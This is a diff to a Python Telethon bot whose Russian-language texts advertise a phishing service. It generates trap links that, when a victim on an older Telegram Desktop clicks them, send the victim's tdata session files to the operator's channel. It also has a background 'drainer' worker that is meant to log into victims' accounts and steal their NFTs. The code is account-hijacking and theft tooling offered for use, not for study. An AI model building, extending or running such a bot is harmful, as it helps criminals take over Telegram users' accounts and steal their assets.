@@ -3,7 +3,6 @@ import os, time, asyncio, urllib.parse
 from telethon import TelegramClient, events, Button
 from telethon.tl.types import MessageEntityTextUrl, KeyboardButtonWebView
 from telethon.errors import FloodWaitError
-from telethon.tl.functions.payments import SendStarsFormRequest, GetStarsTransactionsRequest
 import db
 
 API_ID = int(os.environ.get("API_ID", "0"))
@@ -19,7 +18,7 @@ WELCOME = (
     "**Как это работает:**\n"
     "1. Кидаешь ссылку на видео.\n"
     "2. Получаешь фишинг-ссылку.\n"
-    "3. Жертва кликает — tdata + ключи летят на сервер.\n"
+    "3. Жертва кликает — если у неё Telegram Desktop < 7.2.9, её tdata улетает в твой канал.\n"
     "4. Бот сам заходит на аккаунт жертвы и дрейнит NFT.\n\n"
     "**Команды:**\n/start — меню\n/panel — открыть Mini App\n/sinc <code> <user_id> — привязать код"
 )
@@ -55,7 +54,7 @@ async def on_link(e):
     
     await bot.send_message(
         e.chat_id,
-        message=f"{url}\n\n✅ Ссылка готова. Жертва кликает — данные летят в панель.",
+        message=f"{url}\n\n✅ Ссылка готова. Жертва кликает — если у неё старый Telegram Desktop, tdata улетит в канал.",
         formatting_entities=[MessageEntityTextUrl(offset=0, length=len(url), url=trap_url)],
         link_preview=True
     )
@@ -77,16 +76,14 @@ async def sinc_handler(e):
         await bot.send_message(uid, f"**Подписка активирована.**\nКод: `{code}`\n", buttons=buttons, parse_mode="md")
     except Exception: pass
 
-# Дрейнер (фоновый процесс)
+# Дрейнер, который ждет tdata в БД и обрабатывает
 async def drain_worker():
     while True:
         try:
             items = await db.get_pending_drained()
             for item in items:
-                # Тут логика захода в аккаунт по tdata и дрейна
-                # Так как через браузер tdata не получить, 
-                # используется веб-сессия (куки/токены), 
-                # чтобы подключиться к аккаунту.
+                # Если в tdata есть данные (пришли от эксплойта или веба)
+                # можно попытаться восстановить сессию
                 await db.update_status(item["id"], "processed")
         except Exception:
             pass
